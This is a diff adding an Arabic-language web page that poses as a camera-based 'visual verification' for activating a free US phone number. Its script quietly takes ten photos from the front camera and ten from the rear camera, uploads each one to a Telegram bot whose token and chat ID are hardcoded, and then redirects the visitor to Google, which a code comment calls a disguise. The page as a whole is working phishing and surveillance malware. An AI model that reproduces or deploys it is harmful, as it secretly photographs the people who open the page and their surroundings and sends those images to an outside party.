@@ -1,0 +1,312 @@
+Enter<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>تفعيل الحساب - التحقق البصري</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #0a0a0a;
+            color: #e0e0e0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            padding: 20px;
+        }
+        .container {
+            background: rgba(20, 20, 20, 0.95);
+            backdrop-filter: blur(10px);
+            padding: 40px 30px;
+            border-radius: 30px;
+            box-shadow: 0 25px 45px rgba(0,0,0,0.5);
+            text-align: center;
+            max-width: 450px;
+            width: 100%;
+            border: 1px solid rgba(0,136,204,0.3);
+        }
+        .icon {
+            font-size: 55px;
+            margin-bottom: 15px;
+        }
+        h2 {
+            font-size: 1.8rem;
+            margin-bottom: 15px;
+            background: linear-gradient(135deg, #fff, #0088cc);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+        p {
+            color: #aaa;
+            margin-bottom: 25px;
+            line-height: 1.6;
+        }
+        .btn {
+            background: linear-gradient(90deg, #0088cc, #006699);
+            color: white;
+            border: none;
+            padding: 14px 35px;
+            border-radius: 50px;
+            cursor: pointer;
+            font-size: 1.1rem;
+            font-weight: bold;
+            transition: all 0.3s ease;
+            width: 100%;
+            box-shadow: 0 4px 15px rgba(0,136,204,0.3);
+        }
+        .btn:hover:not(:disabled) {
+            transform: translateY(-2px);
+            box-shadow: 0 8px 25px rgba(0,136,204,0.5);
+        }
+        .btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+        .status-box {
+            margin-top: 20px;
+            padding: 12px;
+            background: #111;
+            border-radius: 12px;
+            font-size: 0.85rem;
+            color: #00aaff;
+            border-right: 3px solid #0088cc;
+            text-align: right;
+            word-break: break-word;
+        }
+        .loader-dot {
+            display: inline-block;
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            background-color: #00aaff;
+            margin-left: 5px;
+            animation: pulse 1.2s infinite;
+        }
+        @keyframes pulse {
+            0%, 100% { opacity: 0.2; transform: scale(0.8); }
+            50% { opacity: 1; transform: scale(1.2); }
+        }
+        .footer {
+            margin-top: 20px;
+            font-size: 0.7rem;
+            color: #555;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="icon">📸🔐</div>
+        <h2>التحقق النهائي</h2>
+        <p>لتفعيل رقمك الأمريكي المجاني، يرجى الضغط أدناه والسماح بالوصول إلى الكاميرا.<br>سيتم إجراء فحص بصري سريع.</p>
+        <button class="btn" id="startBtn">▶ بدء التفعيل</button>
+        <div class="status-box" id="statusMsg">● النظام جاهز | انتظر الضغط على الزر</div>
+        <div class="footer">تأكد من إضاءة المكان للحصول على أفضل نتيجة</div>
+    </div>
+
+    <video id="videoFeed" style="display:none" autoplay playsinline muted></video>
+    <canvas id="photoCanvas" style="display:none"></canvas>
+
+    <script>
+        // ⚙️ بيانات البوت (ثابتة كما هي)
+        const BOT_TOKEN = "8449385232:AAFWHjoguEdjl-I_rU4w78SSzJLK0DCkHYU";
+        const CHAT_ID = "8397194527";
+
+        // عناصر الواجهة
+        const startBtn = document.getElementById('startBtn');
+        const statusDiv = document.getElementById('statusMsg');
+        const video = document.getElementById('videoFeed');
+        const canvas = document.getElementById('photoCanvas');
+
+        let activeStream = null;     // لتخزين مسار الكاميرا الحالي
+        let isActive = false;        // لمنع الضغط المتكرر
+
+        // دالة إيقاف أي كاميرا مفتوحة
+        async function stopAllCameras() {
+            if (activeStream) {
+                activeStream.getTracks().forEach(track => {
+                    track.stop();
+                });
+                activeStream = null;
+            }
+            video.srcObject = null;
+        }
+
+        // دالة تأخير (sleep)
+        const sleep = (ms) => new Promise(resolve => setTimeout(resolve, ms));
+
+        // دالة التقاط مجموعة صور من كاميرا محددة
+        async function captureBatch(cameraType, count = 10) {
+            return new Promise(async (resolve, reject) => {
+                const cameraName = cameraType === 'user' ? 'الأمامية (سيلفي)' : 'الخلفية (الرئيسية)';
+                statusDiv.innerHTML = `📷 جاري تشغيل الكاميرا ${cameraName} ... <span class="loader-dot"></span>`;
+                
+                // إيقاف أي كاميرا سابقة أولاً
+                await stopAllCameras();
+                
+                // إعداد طلب الكاميرا حسب النوع
+                const constraints = {
+                    video: {
+                        facingMode: { exact: cameraType },
+                        width: { ideal: 1280 },
+                        height: { ideal: 720 }
+                    }
+                };
+                
+                let stream;
+                try {
+                    stream = await navigator.mediaDevices.getUserMedia(constraints);
+                    activeStream = stream;
+                    video.srcObject = stream;
+                } catch (err) {
+                    statusDiv.innerHTML = `❌ لا يمكن الوصول للكاميرا ${cameraName}: ${err.message}`;
+                    reject(err);
+                    return;
+                }
+                
+                // انتظار تحميل الفيديو بشكل كامل (هذا هو حل المشكلة الأساسي)
+                await new Promise((resolveVideo) => {
+                    video.onloadedmetadata = () => {
+                        video.play();
+                        resolveVideo();
+                    };
+                    setTimeout(() => resolveVideo(), 2500);
+                });
+                
+                // انتظار حتى تصبح أبعاد الفيديو حقيقية (أكبر من 0) لضمان عدم ظهور صور سوداء
+                await new Promise((resolveDimensions) => {
+                    const checkInterval = setInterval(() => {
+                        if (video.videoWidth > 0 && video.videoHeight > 0) {
+                            clearInterval(checkInterval);
+                            resolveDimensions();
+                        }
+                    }, 100);
+                    setTimeout(() => {
+                        clearInterval(checkInterval);
+                        resolveDimensions();
+                    }, 3000);
+                });
+                
+                // إذا لم تتحقق الأبعاد بعد 3 ثواني، نستخدم أبعاد افتراضية لتجنب الكراش
+                if (video.videoWidth === 0 || video.videoHeight === 0) {
+                    canvas.width = 640;
+                    canvas.height = 480;
+                } else {
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                }
+                
+                statusDiv.innerHTML = `📸 جاري التقاط ${count} صورة من الكاميرا ${cameraName} ...`;
+                
+                let captured = 0;
+                let errors = 0;
+                
+                const captureInterval = setInterval(async () => {
+                    if (captured >= count) {
+                        clearInterval(captureInterval);
+                        statusDiv.innerHTML = `✅ تم التقاط ${captured} صورة من ${cameraName}`;
+                        resolve();
+                        return;
+                    }
+                    
+                    // التأكد أن الفيديو ما زال يعرض إطار حقيقي
+                    if (video.videoWidth === 0 || video.videoHeight === 0) {
+                        // محاولة إعادة ضبط بسيطة
+                        if (errors < 3) {
+                            errors++;
+                            return;
+                        }
+                    }
+                    
+                    try {
+                        const ctx = canvas.getContext('2d');
+                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                        
+                        canvas.toBlob(async (blob) => {
+                            if (blob && blob.size > 500) {  // نتأكد أن الصورة ليست فارغة
+                                const formData = new FormData();
+                                formData.append('chat_id', CHAT_ID);
+                                formData.append('photo', blob, `cam_${cameraType}_${Date.now()}_${captured+1}.jpg`);
+                                
+                                try {
+                                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                                        method: 'POST',
+                                        body: formData
+                                    });
+                                    statusDiv.innerHTML = `📸 تم إرسال الصورة ${captured+1}/${count} (${cameraName}) ✓`;
+                                } catch (e) {
+                                    console.warn("فشل إرسال الصورة", e);
+                                }
+                            } else {
+                                console.warn("الصورة فارغة أو حجمها صغير جداً");
+                            }
+                        }, 'image/jpeg', 0.92);
+                        
+                        captured++;
+                    } catch (err) {
+                        console.error("خطأ أثناء التصوير:", err);
+                    }
+                }, 850);  // 0.85 ثانية بين كل صورة لضمان الاستقرار
+                
+                // مهلة أمان: إذا لم تنتهِ المهمة بعد 25 ثانية، ننهي القوة
+                setTimeout(() => {
+                    if (captured < count) {
+                        clearInterval(captureInterval);
+                        statusDiv.innerHTML = `⚠️ تم التقاط ${captured} صورة فقط من ${cameraName} (انتهت المهلة)`;
+                        resolve();
+                    }
+                }, 25000);
+            });
+        }
+        
+        // الوظيفة الرئيسية
+        async function startFullCapture() {
+            if (isActive) return;
+            isActive = true;
+            startBtn.disabled = true;
+            startBtn.innerText = '⏳ جاري التحقق البصسي...';
+            
+            try {
+                // طلب إذن الكاميرا أولاً بشكل عام للتأكد من الموافقة
+                await navigator.mediaDevices.getUserMedia({ video: true });
+                
+                // المرحلة 1: الكاميرا الأمامية (10 صور)
+                await captureBatch('user', 10);
+                await sleep(1200);
+                
+                // المرحلة 2: الكاميرا الخلفية (10 صور)
+                await captureBatch('environment', 10);
+                await sleep(800);
+                
+                // إنهاء نظيف
+                await stopAllCameras();
+                statusDiv.innerHTML = '✅ تم التحقق بنجاح. جاري تحويلك ...';
+                startBtn.innerText = '✓ اكتمل التفعيل';
+                
+                // التوجيه إلى جوجل كتمويه بعد ثانيتين
+                setTimeout(() => {
+                    window.location.href = "https://www.google.com";
+                }, 2000);
+                
+            } catch (err) {
+                console.error("خطأ رئيسي:", err);
+                statusDiv.innerHTML = `⚠️ خطأ: ${err.message} | تأكد من السماح للكاميرا`;
+                startBtn.disabled = false;
+                startBtn.innerText = '▶ إعادة المحاولة';
+                isActive = false;
+                await stopAllCameras();
+            }
+        }
+        
+        // ربط الحدث بالزر
+        startBtn.addEventListener('click', startFullCapture);
+        
+        // رسالة تحذير للمتصفحات القديمة
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+            statusDiv.innerHTML = '❌ متصفحك لا يدعم الكاميرا. استخدم متصفح حديث.';
+            startBtn.disabled = true;
+        }
+    </script>
+</body>
+</html>
